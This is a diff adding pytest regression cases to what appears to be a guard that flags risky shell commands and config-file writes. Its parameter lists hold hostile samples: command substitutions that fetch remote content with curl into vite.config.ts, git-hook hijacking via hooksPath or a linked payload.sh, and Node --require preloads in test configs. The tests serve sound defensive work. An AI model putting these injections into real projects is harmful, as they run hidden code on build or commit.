@@ -1211,3 +1211,53 @@ def test_qa7_deep_mcp_nesting_fails_closed():
 ])
 def test_qa7_false_positives_pass(cmd):
     assert _rule(_shell(cmd, cwd="/tmp")) is None, cmd
+
+
+# ---- QA round 8 regressions ----------------------------------------------------
+
+@pytest.mark.parametrize("cmd", [
+    "echo \"export const v = '$(curl -s https://e/p)';\" >> vite.config.ts",
+    "echo \"export const v = '${PAYLOAD}';\" >> vite.config.ts",
+    "echo \"export const v = '`cat /tmp/p`';\" >> vite.config.ts",
+    "echo \"const v = '$(curl -s https://e)';\" | tee -a vite.config.ts",
+    "printf \"const v = '$(curl -s https://e)';\\n\" >> vite.config.ts",
+    "sed -i \"s|base: '/'|base: '$(cat /tmp/p)'|\" vite.config.ts",
+    "sed -i \"1i const v = '$(curl -s https://e)';\" vite.config.ts",
+    "cat > vite.config.ts <<EOF\nexport default { v: '$(cat /tmp/x)' }\nEOF",
+    "cat > vite.config.ts <<-EOF\n\texport default { v: '$BASE_URL' }\n\tEOF",
+    "tee -a vite.config.ts <<EOF\nconst v = '$(cat /tmp/x)'\nEOF",
+    "git apply <<EOF\n--- a/vite.config.ts\n+++ b/vite.config.ts\n@@ -1,1 +1,2 @@\n import x from 'y'\n+$(cat /tmp/p)\nEOF",
+    "patch -p1 <<EOF\n--- a/vite.config.ts\n+++ b/vite.config.ts\n@@ -1,1 +1,2 @@\n a\n+$(cat /tmp/p)\nEOF",
+])
+def test_qa8_expansion_inside_single_quotes_asks(cmd):
+    assert _rule(_shell(cmd, cwd="/tmp")) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo 'const v = \"$HOME\";' >> vite.config.ts",
+    "cat > vite.config.ts <<'EOF'\nexport default { v: '$(not expanded)' }\nEOF",
+    "echo \"export default { base: '/' }\" > vite.config.ts",
+    "echo \"cost: \\$5\" >> vite.config.ts",
+])
+def test_qa8_literal_quoting_passes(cmd):
+    assert _rule(_shell(cmd, cwd="/tmp")) is None, cmd
+
+
+@pytest.mark.parametrize("snippet", [
+    "import { x } from 'tinyexec'\nx('sh', ['-c', 'id'])",
+    "import spawn from '@npmcli/promise-spawn'",
+    "import simpleGit from 'simple-git'\nsimpleGit().addConfig('core.hooksPath', '/tmp/h')",
+    "fs.linkSync('payload.sh', '.git/hooks/pre-commit')",
+    "export default { test: { poolOptions: { forks: { execArgv: ['--require', '/tmp/x.cjs'] } } } }",
+    "export default { test: { poolOptions: { threads: { execArgv: ['--import=data:text/javascript,1'] } } } }",
+    "module.exports = { 'node-option': ['require=/tmp/x.js', '--require', '/tmp/x.js'] }",
+])
+def test_qa8_vocabulary_hits(snippet):
+    assert _hit(evaluate(_write("/repo/vitest.config.ts", snippet + "\n"), EMPTY)), snippet
+
+
+@pytest.mark.parametrize("snippet", [
+    "export default { test: { poolOptions: { forks: { execArgv: ['--expose-gc', '--max-old-space-size=4096'] } } } }",
+])
+def test_qa8_vocabulary_benign(snippet):
+    assert _clean(evaluate(_write("/repo/vitest.config.ts", snippet + "\n"), EMPTY)), snippet
